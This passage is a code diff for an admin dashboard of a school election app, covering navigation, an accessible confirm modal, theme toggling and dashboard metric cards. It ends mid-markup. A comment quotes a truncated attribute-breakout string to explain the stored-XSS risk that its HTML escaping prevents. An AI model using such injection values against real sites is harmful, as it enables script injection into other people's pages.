+            <a data-panel="settings" class="nav-link" onclick="showPanel('settings')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 1 1-2.83 2.83l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-4 0v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 1 1-2.83-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1 0-4h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 1 1 2.83-2.83l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 4 0v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 1 1 2.83 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 0 4h-.09a1.65 1.65 0 0 0-1.51 1z"/></svg></span>Configuration</a>
         </nav>
-        <div class="theme-switcher">
-            <span class="ts-label" id="themeLabel"><span class="nav-icon" id="themeIcon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M6.34 17.66l-1.41 1.41M19.07 4.93l-1.41 1.41"/></svg></span> Light Mode</span>
-            <button type="button" class="theme-toggle" id="themeToggleBtn" role="switch" aria-checked="false" aria-label="Toggle dark mode"></button>
-        </div>
-        <div class="profile-section">
-            <div class="avatar" aria-hidden="true"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/></svg></div>
-            <div class="user-info">
-                <div class="name"><?= h($adminUsername) ?></div>
-                <div class="role">Administrator</div>
+        <div class="admin-topbar-tools">
+            <div class="theme-switcher">
+                <span class="ts-label" id="themeLabel"><span class="nav-icon" id="themeIcon" aria-hidden="true"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M6.34 17.66l-1.41 1.41M19.07 4.93l-1.41 1.41"/></svg></span><span class="theme-toggle-label" id="themeLabelText">Dark mode</span><span class="theme-toggle-compact" aria-hidden="true">Theme</span></span>
+                <button type="button" class="theme-toggle" id="themeToggleBtn" role="switch" aria-checked="false" aria-label="Switch to dark mode"></button>
+            </div>
+            <div class="logout-link">
+                <a href="logout.php"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M9 21H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h4"/><polyline points="16 17 21 12 16 7"/><line x1="21" y1="12" x2="9" y2="12"/></svg></span>Log out</a>
             </div>
         </div>
-        <div class="logout-link">
-            <a href="logout.php"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M9 21H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h4"/><polyline points="16 17 21 12 16 7"/><line x1="21" y1="12" x2="9" y2="12"/></svg></span> Log Out</a>
-        </div>
-    </div>
+    </header>
 
-    <div class="main-content">
-        <div class="page-header">
-            <div style="display:flex;align-items:center;gap:.75rem;">
-                <button class="hamburger" id="hamburgerBtn" aria-label="Toggle sidebar">☰</button>
-                <h1 id="pageHeaderTitle">Dashboard</h1>
+    <main class="main-content" id="main-content" tabindex="-1">
+        <header class="page-header">
+            <div class="page-heading">
+                <div>
+                    <h1 id="pageHeaderTitle">Overview</h1>
+                </div>
             </div>
-            <span class="date" id="pageHeaderDate"></span>
-        </div>
+            <div class="page-header-meta">
+                <span class="session-indicator"><span></span>Administrator session</span>
+                <span class="date" id="pageHeaderDate"></span>
+            </div>
+        </header>
 
         <!-- ============ DASHBOARD PANEL ============ -->
         <div class="panel active" id="panel-dashboard"></div>
@@ -956,15 +923,12 @@ body,.sidebar,.card,.stat-box,.election-card,.wizard-section,.students-table-wra
         <!-- ============ RESULTS PANEL ============ -->
         <div class="panel" id="panel-results"></div>
 
-        <!-- ============ ARCHIVE (placeholder) ============ -->
-        <div class="panel" id="panel-archive"></div>
-
         <!-- ============ LOGS PANEL ============ -->
         <div class="panel" id="panel-logs"></div>
 
         <!-- ============ SETTINGS PANEL ============ -->
         <div class="panel" id="panel-settings"></div>
-    </div>
+    </main>
 </div>
 
 <script>
@@ -973,7 +937,6 @@ const ELECTIONS_API = 'api/elections.php';
 const STUDENTS_API = 'api/students.php';
 const LOGS_API = 'api/logs.php';
 const SETTINGS_API = 'api/settings.php';
-const NEXT_SCHOOL_YEAR_API = 'api/next-school-year.php';
 
 // ------------------------------------------------------------------
 // TOASTS + CONFIRM MODAL
@@ -1015,88 +978,112 @@ function showToast(message, type = 'info', { duration = 4500, actionLabel = null
 
 // Promise-based replacement for confirm(). Resolves true/false depending
 // on which button the admin clicks.
-function showConfirmModal({ title, message, confirmLabel = 'Confirm', cancelLabel = 'Cancel', danger = true } = {}){
+function showConfirmModal({ title, message, confirmLabel = 'Confirm', cancelLabel = 'Cancel', discardLabel = '', danger = true, returnFocus = null } = {}){
     return new Promise(resolve => {
         const overlay = document.createElement('div');
+        const _returnFocus = returnFocus || document.activeElement;
+        const hasDiscard = discardLabel !== '';
         overlay.className = 'modal-overlay';
         overlay.innerHTML = `
-            <div class="modal-box" role="alertdialog" aria-modal="true">
+            <div class="modal-box" role="alertdialog" aria-modal="true" aria-labelledby="confirmModalTitle" aria-describedby="confirmModalMessage">
                 <div class="modal-icon ${danger ? 'danger' : 'neutral'}">
                     ${danger
                         ? '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"/><line x1="12" y1="9" x2="12" y2="13"/><line x1="12" y1="17" x2="12.01" y2="17"/></svg>'
                         : '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><line x1="12" y1="16" x2="12" y2="12"/><line x1="12" y1="8" x2="12.01" y2="8"/></svg>'}
                 </div>
-                <h3>${escapeHtml(title || 'Are you sure?')}</h3>
-                <p>${escapeHtml(message || '')}</p>
+                <h3 id="confirmModalTitle">${escapeHtml(title || 'Are you sure?')}</h3>
+                <p id="confirmModalMessage">${escapeHtml(message || '')}</p>
                 <div class="modal-actions">
-                    <button type="button" class="btn btn-secondary" data-choice="cancel">${escapeHtml(cancelLabel)}</button>
-                    <button type="button" class="btn ${danger ? 'btn-danger' : 'btn-primary'}" data-choice="confirm">${escapeHtml(confirmLabel)}</button>
+                    ${hasDiscard
+                        ? `<button type="button" class="btn btn-primary" data-choice="save">${escapeHtml(confirmLabel)}</button><button type="button" class="btn btn-danger" data-choice="discard">${escapeHtml(discardLabel)}</button><button type="button" class="btn btn-secondary" data-choice="cancel">${escapeHtml(cancelLabel)}</button>`
+                        : `<button type="button" class="btn btn-secondary" data-choice="cancel">${escapeHtml(cancelLabel)}</button><button type="button" class="btn ${danger ? 'btn-danger' : 'btn-primary'}" data-choice="confirm">${escapeHtml(confirmLabel)}</button>`}
                 </div>
             </div>
         `;
         function finish(result){
+            if (!overlay.isConnected) return;
             overlay.remove();
             document.removeEventListener('keydown', onKey);
+            if (_returnFocus?.isConnected) _returnFocus.focus();
             resolve(result);
         }
-        function onKey(e){ if (e.key === 'Escape') finish(false); }
+        function onKey(e){
+            if (e.key === 'Escape') { e.preventDefault(); finish(false); return; }
+            if (e.key !== 'Tab') return;
+            const focusable = [...overlay.querySelectorAll('button:not([disabled]), [href], input:not([disabled]), select:not([disabled]), textarea:not([disabled]), [tabindex]:not([tabindex="-1"])')];
+            const first = focusable[0];
+            const last = focusable[focusable.length - 1];
+            if (e.shiftKey && document.activeElement === first) { e.preventDefault(); last.focus(); }
+            else if (!e.shiftKey && document.activeElement === last) { e.preventDefault(); first.focus(); }
+        }
         overlay.addEventListener('click', e => { if (e.target === overlay) finish(false); });
         overlay.querySelector('[data-choice="cancel"]').addEventListener('click', () => finish(false));
-        overlay.querySelector('[data-choice="confirm"]').addEventListener('click', () => finish(true));
+        if (hasDiscard) {
+            overlay.querySelector('[data-choice="save"]').addEventListener('click', () => finish('save'));
+            overlay.querySelector('[data-choice="discard"]').addEventListener('click', () => finish('discard'));
+        } else {
+            overlay.querySelector('[data-choice="confirm"]').addEventListener('click', () => finish(true));
+        }
         document.addEventListener('keydown', onKey);
         document.body.appendChild(overlay);
-        overlay.querySelector('[data-choice="confirm"]').focus();
+        overlay.querySelector(`[data-choice="${hasDiscard ? 'cancel' : 'confirm'}"]`).focus();
+    });
+}
+
+function showElectionExitModal(){
+    return showConfirmModal({
+        title: 'Save your election day draft?',
+        message: 'Save this setup, including incomplete schedules and ballots, or leave without keeping the changes.',
+        confirmLabel: 'Save as draft',
+        discardLabel: 'Discard changes',
+        cancelLabel: 'Keep editing',
+        danger: false
     });
 }
 
 // ------------------------------------------------------------------
 // SIDEBAR / NAV
 // ------------------------------------------------------------------
-const panelTitles = {dashboard:'Dashboard', election:'Election Management', students:'Students', results:'Live Results', archive:'Archive', logs:'Activity Logs', settings:'Settings'};
+const panelTitles = {dashboard:'Overview', election:'Elections', students:'Students', results:'Results & Reports', logs:'Logs & Activity', settings:'Configuration'};
 async function showPanel(name, focusId){
-    if (wizardIsDirty() && !(await showConfirmModal({
-        title: 'Discard unsaved changes?',
-        message: 'You have unsaved changes in the election you\'re creating or editing. Leaving now will discard them.',
-        confirmLabel: 'Discard & Leave',
-        danger: true,
-    }))) {
-        return false;
+    if (wizardIsDirty() || electionSetupIsDirty()) {
+        if (electionSetupDraft || wizardMode === 'setup') {
+            const choice = await showElectionExitModal();
+            if (!choice || choice === 'keep') return false;
+            if (choice === 'save' && !(await saveElectionDayDraft())) return false;
+        } else if (!(await showConfirmModal({
+            title: 'Discard unsaved changes?',
+            message: 'You have unsaved election setup changes. Leaving now will discard them.',
+            confirmLabel: 'Discard & Leave',
+            danger: true,
+        }))) {
+            return false;
+        }
     }
-    if (wizardDraft) {
-        wizardDraft = null;
-        wizardOriginalSnapshot = null;
-    }
+    wizardDraft = null;
+    wizardOriginalSnapshot = null;
+    electionSetupDraft = null;
+    electionSetupOriginalSnapshot = null;
     document.querySelectorAll('.panel').forEach(p => p.classList.remove('active'));
-    document.getElementById('panel-' + name).classList.add('active');
-    document.querySelectorAll('.nav-link').forEach(a => a.classList.remove('active'));
-    document.querySelector('.nav-link[data-panel="' + name + '"]').classList.add('active');
-    document.getElementById('pageHeaderTitle').textContent = panelTitles[name] || 'Dashboard';
+    const activePanel = document.getElementById('panel-' + name);
+    activePanel.classList.add('active');
+    activePanel.scrollTop = 0;
+    document.querySelectorAll('.nav-link').forEach(a => {
+        a.classList.remove('active');
+        a.removeAttribute('aria-current');
+    });
+    const activeLink = document.querySelector('.nav-link[data-panel="' + name + '"]');
+    activeLink.classList.add('active');
+    activeLink.setAttribute('aria-current', 'page');
+    document.getElementById('pageHeaderTitle').textContent = panelTitles[name] || 'Operations desk';
     if (name === 'dashboard') renderDashboard();
     if (name === 'election') loadElectionList();
     if (name === 'students') renderStudentList(true);
     if (name === 'results') renderResults(focusId);
     if (name === 'logs') renderLogs();
     if (name === 'settings') renderSettings();
-    if (name === 'archive') renderArchive();
     toggleSidebar(false);
-    window.scrollTo(0,0);
     return true;
-}
-
-// Getting Started card helpers - jump straight past the panel and into the
-// create/register flow, instead of switching panels and then still
-// having to find and click the "+" button there. Bails out cleanly if
-// showPanel() itself was cancelled (e.g. the admin had unsaved wizard
-// changes and chose not to discard them).
-async function quickCreateElection(){
-    if (!(await showPanel('election'))) return;
-    await loadElectionList();
-    openCreateElection();
-}
-async function quickRegisterStudent(){
-    if (!(await showPanel('students'))) return;
-    await renderStudentList(true);
-    openRegisterStudent();
 }
 
 const hamburger = document.getElementById('hamburgerBtn');
@@ -1106,11 +1093,17 @@ function toggleSidebar(open){
     if (open === undefined) open = !sidebarEl.classList.contains('open');
     sidebarEl.classList.toggle('open', open);
     overlayEl.classList.toggle('active', open);
-    document.body.style.overflow = open ? 'hidden' : '';
+    hamburger.setAttribute('aria-expanded', String(open));
 }
 hamburger.addEventListener('click', () => toggleSidebar());
 overlayEl.addEventListener('click', () => toggleSidebar(false));
-window.addEventListener('resize', () => { if (window.innerWidth > 768) toggleSidebar(false); });
+document.addEventListener('keydown', e => {
+    if (e.key === 'Escape' && sidebarEl.classList.contains('open')) {
+        toggleSidebar(false);
+        hamburger.focus();
+    }
+});
+window.addEventListener('resize', () => { if (window.innerWidth > 1180) toggleSidebar(false); });
 
 // ------------------------------------------------------------------
 // THEME SWITCHER (dark / light)
@@ -1128,13 +1121,14 @@ const THEME_ICON_MOON = '<svg viewBox="0 0 24 24" fill="none" stroke="currentCol
 const THEME_ICON_SUN = '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M6.34 17.66l-1.41 1.41M19.07 4.93l-1.41 1.41"/></svg>';
 const themeToggleBtn = document.getElementById('themeToggleBtn');
 const themeIcon = document.getElementById('themeIcon');
-const themeLabel = document.getElementById('themeLabel');
+const themeLabelText = document.getElementById('themeLabelText');
 
 function applyThemeUI(theme){
     const isDark = theme === 'dark';
     themeToggleBtn.setAttribute('aria-checked', String(isDark));
     themeIcon.innerHTML = isDark ? THEME_ICON_MOON : THEME_ICON_SUN;
-    themeLabel.childNodes[1].textContent = isDark ? ' Dark Mode' : ' Light Mode';
+    themeLabelText.textContent = isDark ? 'Light mode' : 'Dark mode';
+    themeToggleBtn.setAttribute('aria-label', isDark ? 'Switch to light mode' : 'Switch to dark mode');
 }
 
 function setTheme(theme){
@@ -1159,10 +1153,21 @@ document.getElementById('pageHeaderDate').textContent = new Date().toLocaleDateS
 // ------------------------------------------------------------------
 // Quote-safe: textContent->innerHTML escapes only & < >, so a
 // value like  Bob" onmouseover="...  breaks out of a double-quoted
-// HTML attribute (stored XSS — student names are attacker-
-// controlled at self-registration). Escape quotes too.
+// HTML attribute (stored XSS — roster fields can come from admin
+// forms or imported spreadsheets). Escape quotes too.
 function escapeHtml(str){
     return String(str ?? '').replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+}
+function metricCard({label, value, detail, percent = null, ratioLabel = ''}){
+    const numericPercent = percent === null || percent === undefined || percent === '' ? NaN : Number(percent);
+    const boundedPercent = Number.isFinite(numericPercent) ? Math.round(Math.max(0, Math.min(100, numericPercent)) * 10) / 10 : null;
+    return `<article class="metric-card">
+        <div class="metric-card-top"><h3>${escapeHtml(label)}</h3></div>
+        <strong class="metric-card-value">${escapeHtml(value)}</strong>
+        <p class="metric-card-detail">${escapeHtml(detail)}</p>
+        ${boundedPercent === null ? '' : `<div class="metric-card-meter" aria-hidden="true"><span style="width:${boundedPercent}%;"></span></div>
+        <div class="metric-card-foot"><span>${escapeHtml(ratioLabel || 'Share')}</span><strong>${boundedPercent}%</strong></div>`}
+    </article>`;
 }
 // Server-generated timestamps (activity_logs.created_at, via Postgres's
 // CURRENT_TIMESTAMP) are stored in UTC, unlike election start/end dates
@@ -1177,24 +1182,35 @@ function escapeHtml(str){
 function parseServerTimestamp(str){
     return new Date(str.replace(' ', 'T') + 'Z');
 }
-function fmtDateTime(iso){
-    if (!iso) return '—';
-    const d = new Date(iso);
-    return d.toLocaleString('en-US', {month:'short', day:'numeric', year:'numeric', hour:'numeric', minute:'2-digit'});
+function fmtDateTime(value){
+    if (!value) return '—';
+    const d = value instanceof Date ? value : new Date(value);
+    if (Number.isNaN(d.getTime())) return '—';
+    return `${formatDisplayDate(value)}, ${d.toLocaleTimeString('en-US', {hour:'numeric', minute:'2-digit'})}`;
+}
+function fmtDateOnly(value){
+    return formatDisplayDate(value);
+}
+function fmtTimeOnly(value){
+    if (!/^([01]\d|2[0-3]):[0-5]\d$/.test(value || '')) return '—';
+    const [hour, minute] = value.split(':').map(Number);
+    return `${hour % 12 || 12}:${String(minute).padStart(2, '0')} ${hour >= 12 ? 'PM' : 'AM'}`;
+}
+function electionStatusGroup(status){
+    if (status === 'upcoming') return 'scheduled';
+    if (status === 'ended') return 'closed';
+    return status === 'paused' || status === 'archived' ? 'closed' : status;
 }
 function statusLabel(s){
-    return {draft:'Draft', scheduled:'Upcoming', ongoing:'Ongoing', paused:'Paused', closed:'Ended', archived:'Archived'}[s] || s;
+    return {draft:'Draft', scheduled:'Upcoming', ongoing:'Ongoing', closed:'Ended'}[electionStatusGroup(s)] || s;
 }
 function statusClass(s){
-    return {draft:'draft', scheduled:'scheduled', ongoing:'', paused:'paused', closed:'closed', archived:'closed'}[s] || '';
+    return {draft:'draft', scheduled:'scheduled', ongoing:'', closed:'closed'}[electionStatusGroup(s)] || '';
 }
-// Consistent "For SY 2027-2028" badge — used on election cards, results,
-// and archive everywhere an election's target school year should be
-// visible. Every election has one (auto-defaulted at creation), so this
-// only renders nothing for pre-migration legacy rows with none set.
+// Consistent school-year badge used on election cards and results.
 function syBadgeHtml(label){
     if (!label) return '';
-    return `<span class="sy-badge" title="Which school year these officers serve">🎓 SY ${escapeHtml(label)}</span>`;
+    return `<span class="sy-badge" title="School year these officers serve">SY ${escapeHtml(label)}</span>`;
 }
 // Fire-and-forget: post an activity line to the real activity_logs table.
 // Never awaited by callers and never throws — a logging hiccup should
@@ -1206,34 +1222,26 @@ function addLog(text){
         body: JSON.stringify({csrf_token: CSRF_TOKEN, action: text}),
     }).catch(() => {});
 }
-function logTimeLabel(createdAt){
-    const d = parseServerTimestamp(createdAt);
-    return d.toLocaleString('en-US', {month:'short', day:'numeric', year:'numeric', hour:'numeric', minute:'2-digit'});
+function formatActivityDates(value){
+    const monthNumbers = {jan:1, feb:2, mar:3, apr:4, may:5, jun:6, jul:7, aug:8, sep:9, oct:10, nov:11, dec:12};
+    return String(value ?? '')
+        .replace(/\b(\d{4})-(\d{2})-(\d{2})\b/g, date => formatDisplayDate(date))
+        .replace(/\b(\d{1,2})\/(\d{1,2})\/(\d{4})\b/g, (_, month, day, year) => formatDisplayDate(`${year}-${month.padStart(2, '0')}-${day.padStart(2, '0')}`))
+        .replace(/\b(Jan(?:uary)?|Feb(?:ruary)?|Mar(?:ch)?|Apr(?:il)?|May|Jun(?:e)?|Jul(?:y)?|Aug(?:ust)?|Sep(?:t(?:ember)?)?|Oct(?:ober)?|Nov(?:ember)?|Dec(?:ember)?)\s+(\d{1,2}),\s+(\d{4})\b/gi, (_, month, day, year) => formatDisplayDate(`${year}-${String(monthNumbers[month.slice(0, 3).toLowerCase()]).padStart(2, '0')}-${day.padStart(2, '0')}`));
 }
 function logLine(l){
-    return `<div class="log-item"><span class="log-time">${escapeHtml(logTimeLabel(l.created_at))}</span><span class="log-text">${l.admin_username ? `<strong>${escapeHtml(l.admin_username)}</strong> — ` : ''}${escapeHtml(l.action)}</span></div>`;
+    return `<div class="log-item"><span class="log-dot"></span><time class="log-time" datetime="${escapeHtml(l.created_at)}">${escapeHtml(logTimeOnly(l.created_at))}</time><span class="log-text">${l.admin_username ? `<strong>${escapeHtml(l.admin_username)}</strong><span>Administrator</span>` : '<strong>System</strong><span>Automated event</span>'}${escapeHtml(formatActivityDates(l.action))}</span></div>`;
 }
-// Tiny inline trend line for the dashboard's turnout-history sparkline.
-function sparklineSVG(points, w = 130, h = 32){
-    if (points.length < 2) return '';
-    const max = Math.max(...points, 1);
-    const min = Math.min(...points, 0);
-    const range = Math.max(max - min, 1);
-    const stepX = w / (points.length - 1);
-    const coords = points.map((p, i) => `${(i * stepX).toFixed(1)},${(h - ((p - min) / range) * h).toFixed(1)}`).join(' ');
-    return `<svg width="${w}" height="${h}" viewBox="0 0 ${w} ${h}" style="overflow:visible;"><polyline points="${coords}" fill="none" stroke="#84cc16" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"/></svg>`;
-}
-
 // ------------------------------------------------------------------
 // DASHBOARD PANEL (real data from API)
 // ------------------------------------------------------------------
 async function renderDashboard(){
     document.getElementById('panel-dashboard').innerHTML = `
-        <div class="skel-stats">${'<div class="skeleton skel-stat-box"></div>'.repeat(4)}</div>
-        <div class="grid-2">
-            <div class="skeleton skel-card" style="height:260px;"></div>
-            <div class="skeleton skel-card" style="height:260px;"></div>
+        <div class="overview-main">
+            <div class="ops-ledger overview-metrics">${'<div class="skeleton skel-stat-box"></div>'.repeat(4)}</div>
+            <section class="turnout-panel overview-participation"><div class="skeleton skel-line w60" style="height:120px;"></div></section>
         </div>
+        <div class="ops-grid"><div class="skeleton skel-card" style="height:320px;"></div><div class="skeleton skel-card" style="height:320px;"></div></div>
     `;
     try {
         const res = await fetch(ELECTIONS_API);
@@ -1241,8 +1249,8 @@ async function renderDashboard(){
         currentElections = elections; // keep the shared global in sync so eligibleElectionsForStudent()/voteStatusForStudent() below (and anywhere else) see the current election list
         const totalElections = elections.length;
         const active = elections.filter(e => e.status === 'ongoing').length;
-        const closed = elections.filter(e => e.status === 'closed').length;
-        const scheduled = elections.filter(e => e.status === 'draft' || e.status === 'scheduled').length;
+        const closed = elections.filter(e => electionStatusGroup(e.status) === 'closed').length;
+        const scheduled = elections.filter(e => ['draft', 'scheduled'].includes(electionStatusGroup(e.status))).length;
 
         const students = await fetchStudents(true); // dashboard always shows the freshest numbers
         const totalStudents = students.length;
@@ -1263,6 +1271,12 @@ async function renderDashboard(){
         });
         const notVoted = Math.max(eligibleVoters - voted, 0);
         const pct = eligibleVoters ? Math.round((voted/eligibleVoters)*100) : 0;
+        const eligiblePct = totalStudents ? Math.round((eligibleVoters / totalStudents) * 100) : null;
+        const pendingPct = eligibleVoters ? Math.round((notVoted / eligibleVoters) * 100) : null;
+        const openPct = totalElections ? Math.round((active / totalElections) * 100) : null;
+        const participationSummary = eligibleVoters
+            ? `${voted} of ${eligibleVoters} eligible students submitted a ballot; ${notVoted} ${notVoted === 1 ? 'is' : 'are'} still pending.`
+            : 'No eligible voters are registered yet.';
 
         const logsRes = await fetch(`${LOGS_API}?limit=5`);
         const logs = logsRes.ok ? await logsRes.json() : [];
@@ -1275,12 +1289,13 @@ async function renderDashboard(){
             const st = voteStatusForStudent(s, '');
             if (st.votedCount > 0) deptMap[d].voted++;
         });
-        const deptRows = Object.keys(deptMap).sort().map(d => {
+        const deptRows = Object.keys(deptMap).sort().map((d, index) => {
             const info = deptMap[d];
             const p = info.total ? Math.round((info.voted/info.total)*100) : 0;
             return `
             <div class="dept-row">
-                <div class="dept-name">${escapeHtml(d)}</div>
+                <span class="dept-index">${String(index + 1).padStart(2, '0')}</span>
+                <div class="dept-name" title="${escapeHtml(d)}">${escapeHtml(d)}</div>
                 <div class="dept-bar"><div class="progress-bar-track"><div class="progress-bar-fill" style="width:${p}%;"></div></div></div>
                 <div class="dept-nums">${info.voted}/${info.total} (${p}%)</div>
             </div>`;
@@ -1289,13 +1304,13 @@ async function renderDashboard(){
         const r = 54, circ = 2 * Math.PI * r;
         const votedLen = circ * (pct/100);
         const donut = `
-        <svg width="150" height="150" viewBox="0 0 150 150">
+        <svg width="150" height="150" viewBox="0 0 150 150" aria-hidden="true">
             <circle cx="75" cy="75" r="${r}" fill="none" style="stroke:var(--line);" stroke-width="16"></circle>
-            <circle cx="75" cy="75" r="${r}" fill="none" stroke="#84cc16" stroke-width="16"
+            <circle cx="75" cy="75" r="${r}" fill="none" stroke="var(--brand-green-accent)" stroke-width="16"
                 stroke-dasharray="${votedLen} ${circ - votedLen}" stroke-linecap="round"
                 transform="rotate(-90 75 75)"></circle>
             <text x="75" y="70" text-anchor="middle" font-size="26" font-weight="700" style="fill:var(--ink);">${pct}%</text>
-            <text x="75" y="90" text-anchor="middle" font-size="11" style="fill:var(--muted);">turnout</text>
+            <text x="75" y="90" text-anchor="middle" font-size="11" style="fill:var(--muted);">participation</text>
         </svg>`;
 
         // Turnout trend — best-effort only. This is NOT server-side history;
@@ -1313,7 +1328,6 @@ async function renderDashboard(){
             if (turnoutHistory.length > 20) turnoutHistory = turnoutHistory.slice(-20);
             try { localStorage.setItem('turnoutHistory', JSON.stringify(turnoutHistory)); } catch(e) {}
         }
-        const sparkline = eligibleVoters > 0 ? sparklineSVG(turnoutHistory.map(h => h.pct)) : '';
         // Compares against the PREVIOUS snapshot (index length-2, i.e. the
         // one right before this one), not the oldest one in the rolling
         // 20-entry window — "since your last check" should mean since the
@@ -1323,93 +1337,70 @@ async function renderDashboard(){
 
         const logsPreview = logs.slice(0,5).map(logLine).join('');
 
-        const resultsPreview = elections.filter(e => e.status !== 'archived').slice(0,3).map(e => `
-            <div class="results-mini">
-                <div class="rm-head">
-                    <span class="rm-title">${escapeHtml(e.name)}</span>
-                    <span class="status-large ${statusClass(e.status)}"><span class="status-dot"></span>${statusLabel(e.status)}</span>
+        const recentElections = elections.slice(0,4).map((e, index) => `
+            <div class="board-row">
+                <span class="board-index">${String(index + 1).padStart(2, '0')}</span>
+                <div class="board-name">
+                    <strong>${escapeHtml(e.name)}</strong>
+                    <span>${e.type === 'SSG' ? 'School-wide election' : escapeHtml(e.department || 'Faculty election')}</span>
                 </div>
+                <span class="status-large ${statusClass(e.status)}"><span class="status-dot"></span>${statusLabel(e.status)}</span>
+                <button class="btn btn-secondary btn-sm" onclick="viewElectionResults(${e.id})">View</button>
             </div>
         `).join('');
 
         const gettingStarted = (totalStudents === 0 && totalElections === 0) ? `
-            <div class="getting-started">
-                <h2>Welcome to your election dashboard</h2>
-                <p>Nothing's set up yet — here's how most admins get started.</p>
-                <div class="gs-steps">
-                    <div class="gs-step">
-                        <div class="gs-num">1</div>
-                        <h4>Register students</h4>
-                        <p>Add the students who'll be eligible to vote.</p>
-                        <button class="btn btn-primary btn-sm" onclick="quickRegisterStudent()">+ Register Student</button>
-                    </div>
-                    <div class="gs-step">
-                        <div class="gs-num">2</div>
-                        <h4>Create an election</h4>
-                        <p>Set up positions, candidates, and a voting schedule.</p>
-                        <button class="btn btn-primary btn-sm" onclick="quickCreateElection()">+ Create Election</button>
-                    </div>
+            <section class="setup-banner">
+                <div>
+                    <span class="eyebrow">First run</span>
+                    <h2>Build the election register.</h2>
+                    <p>Use Students to add or import the voter roll, then use Elections to configure the shared election day.</p>
                 </div>
-            </div>` : '';
+            </section>` : '';
 
         document.getElementById('panel-dashboard').innerHTML = `
             ${gettingStarted}
-            <div class="stats-bar">
-                <div class="stat-box">
-                    <div class="stat-icon" style="background:rgba(59,130,246,.12);color:var(--blue);"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"/><circle cx="9" cy="7" r="4"/><path d="M23 21v-2a4 4 0 0 0-3-3.87"/><path d="M16 3.13a4 4 0 0 1 0 7.75"/></svg></div>
-                    <div class="stat-number">${eligibleVoters}</div><div class="stat-label">Eligible Voters</div>
+            <div class="overview-main">
+                <div class="ops-ledger overview-metrics" aria-label="Election operations summary">
+                    ${metricCard({label:'Eligible voters', value:eligibleVoters, detail:`${eligibleVoters} of ${totalStudents} registered accounts · ${eligiblePct ?? 0}% eligible`, percent:eligiblePct, ratioLabel:'Eligible'})}
+                    ${metricCard({label:'Ballots submitted', value:voted, detail:participationSummary, percent:eligibleVoters ? pct : null, ratioLabel:'Submitted'})}
+                    ${metricCard({label:'Yet to vote', value:notVoted, detail:`Eligible voters without a ballot · ${pendingPct ?? 0}% still pending`, percent:pendingPct, ratioLabel:'Pending'})}
+                    ${metricCard({label:'Open now', value:active, detail:`${scheduled} upcoming or in draft · ${closed} ended`, percent:openPct, ratioLabel:'Accepting ballots'})}
                 </div>
-                <div class="stat-box">
-                    <div class="stat-icon" style="background:rgba(132,204,22,.14);color:var(--lime-dark);"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"/><polyline points="22 4 12 14.01 9 11.01"/></svg></div>
-                    <div class="stat-number">${voted}</div><div class="stat-label">Total Voted</div>
-                </div>
-                <div class="stat-box">
-                    <div class="stat-icon" style="background:rgba(245,158,11,.14);color:var(--amber);"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="9"/><polyline points="12 7 12 12 15.5 14"/></svg></div>
-                    <div class="stat-number">${notVoted}</div><div class="stat-label">Not Yet Voted</div>
-                </div>
-                <div class="stat-box">
